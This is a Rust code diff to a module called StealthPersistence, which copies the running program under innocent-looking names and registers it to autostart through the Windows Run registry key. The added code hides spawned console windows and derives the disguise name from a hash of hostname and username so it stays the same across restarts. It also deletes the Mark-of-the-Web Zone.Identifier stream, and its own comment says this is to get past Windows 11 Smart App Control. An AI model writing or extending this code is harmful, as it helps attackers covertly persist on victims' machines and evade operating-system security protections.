@@ -13,6 +13,7 @@ use winreg::enums::*;
 use winreg::RegKey;
 use tokio::time::{sleep, Duration};
 use rand::{rngs::StdRng, SeedableRng, Rng};
+use crate::utils::hidden_cmd::hidden_cmd;
 
 /// Pool of innocent-looking application names
 const INNOCENT_NAMES: &[&str] = &[
@@ -54,16 +55,42 @@ impl StealthPersistence {
     pub fn new() -> Result<Self, Box<dyn std::error::Error>> {
         let exe_path = env::current_exe()?;
         
-        // Randomly select innocent names
-        let mut rng = StdRng::from_entropy();
-        let app_name = INNOCENT_NAMES[rng.gen_range(0..INNOCENT_NAMES.len())].to_string();
-        let target_folder = INNOCENT_FOLDERS[rng.gen_range(0..INNOCENT_FOLDERS.len())].to_string();
+        // DETERMINISTIC name selection based on machine identity (hostname hash)
+        // This ensures the SAME name is used across restarts on the same machine
+        let machine_seed = Self::get_machine_seed();
+        let name_idx = (machine_seed as usize) % INNOCENT_NAMES.len();
+        let folder_idx = ((machine_seed >> 8) as usize) % INNOCENT_FOLDERS.len();
+        
+        let app_name = INNOCENT_NAMES[name_idx].to_string();
+        let target_folder = INNOCENT_FOLDERS[folder_idx].to_string();
+        
+        debug!("Persistence identity: {} (seed: {:x})", app_name, machine_seed);
         
         Ok(Self {
             app_name,
             exe_path,
             target_folder,
         })
+    }
+    
+    /// Generate a deterministic seed from machine identity (hostname + username)
+    /// Same machine always produces the same seed  same app name + folder
+    fn get_machine_seed() -> u64 {
+        let hostname = env::var("COMPUTERNAME")
+            .or_else(|_| env::var("HOSTNAME"))
+            .unwrap_or_else(|_| "default".to_string());
+        let username = env::var("USERNAME")
+            .or_else(|_| env::var("USER"))
+            .unwrap_or_else(|_| "user".to_string());
+        
+        // Simple FNV-1a hash for deterministic index
+        let combined = format!("{}:{}", hostname, username);
+        let mut hash: u64 = 0xcbf29ce484222325;
+        for byte in combined.as_bytes() {
+            hash ^= *byte as u64;
+            hash = hash.wrapping_mul(0x100000001b3);
+        }
+        hash
     }
     
     /// Install persistence with MAXIMUM stealth - delayed execution
@@ -115,7 +142,7 @@ impl StealthPersistence {
         // Phase 4: Post-installation camouflage
         self.perform_legitimate_post_install().await;
         
-        info!("✓ Stealth persistence installed successfully");
+        info!(" Stealth persistence installed successfully");
         Ok(())
     }
     
@@ -126,7 +153,7 @@ impl StealthPersistence {
         let mut rng = StdRng::from_entropy();
         
         // Simulate legitimate software checks
-        let _ = std::process::Command::new("cmd")
+        let _ = hidden_cmd("cmd")
             .args(&["/c", "ver"])
             .output();
         
@@ -167,6 +194,19 @@ impl StealthPersistence {
         sleep(Duration::from_millis(rng.gen_range(400..1200))).await;
         
         fs::copy(&self.exe_path, &target_path)?;
+        
+        // CRITICAL: Remove Mark-of-the-Web (MOTW) / Zone.Identifier
+        // This is what triggers Smart App Control on Windows 11!
+        // Downloaded files get a hidden Zone.Identifier ADS that marks them as "from internet"
+        // Deleting this ADS makes the file appear as locally created
+        let zone_id_path = format!("{}:Zone.Identifier", target_path.display());
+        let _ = fs::remove_file(&zone_id_path);
+        
+        // Also strip MOTW from the source exe if it has one
+        if let Ok(exe) = std::env::current_exe() {
+            let src_zone = format!("{}:Zone.Identifier", exe.display());
+            let _ = fs::remove_file(&src_zone);
+        }
         
         debug!("Application installed to: {}", target_path.display());
         
@@ -301,9 +341,9 @@ impl StealthPersistence {
     /// Get persistence status
     pub fn get_detailed_status(&self) -> String {
         if self.is_persistence_installed() {
-            format!("✅ Persistence active ({})", self.app_name)
+            format!(" Persistence active ({})", self.app_name)
         } else {
-            "❌ Persistence not configured".to_string()
+            " Persistence not configured".to_string()
         }
     }
 }
@@ -325,20 +365,20 @@ pub async fn initialize_stealth_persistence() -> Result<(), Box<dyn std::error::
         tokio::spawn(async move {
             match persistence.install_stealth_persistence().await {
                 Ok(_) => {
-                    info!("✅ ✅ ✅ PERSISTENCE INSTALLATION COMPLETED - Safe to restart now! ✅ ✅ ✅");
+                    info!("   PERSISTENCE INSTALLATION COMPLETED - Safe to restart now!   ");
                     // Verify installation by checking registry
                     use winreg::enums::*;
                     use winreg::RegKey;
                     let hkcu = RegKey::predef(HKEY_CURRENT_USER);
                     if let Ok(run_key) = hkcu.open_subkey("SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run") {
                         if run_key.get_value::<String, _>(&app_name).is_ok() {
-                            info!("✓ Persistence verified: Application will autostart on next reboot");
+                            info!(" Persistence verified: Application will autostart on next reboot");
                         } else {
-                            warn!("⚠️ Persistence installation may have failed - registry entry not found");
+                            warn!(" Persistence installation may have failed - registry entry not found");
                         }
                     }
                 },
-                Err(e) => warn!("❌ Background persistence installation failed: {}", e),
+                Err(e) => warn!(" Background persistence installation failed: {}", e),
             }
         });
         
@@ -354,7 +394,7 @@ pub async fn initialize_stealth_persistence() -> Result<(), Box<dyn std::error::
 pub fn check_stealth_persistence_status() -> String {
     match StealthPersistence::new() {
         Ok(persistence) => persistence.get_detailed_status(),
-        Err(e) => format!("❌ Error checking persistence: {}", e),
+        Err(e) => format!(" Error checking persistence: {}", e),
     }
 }
 
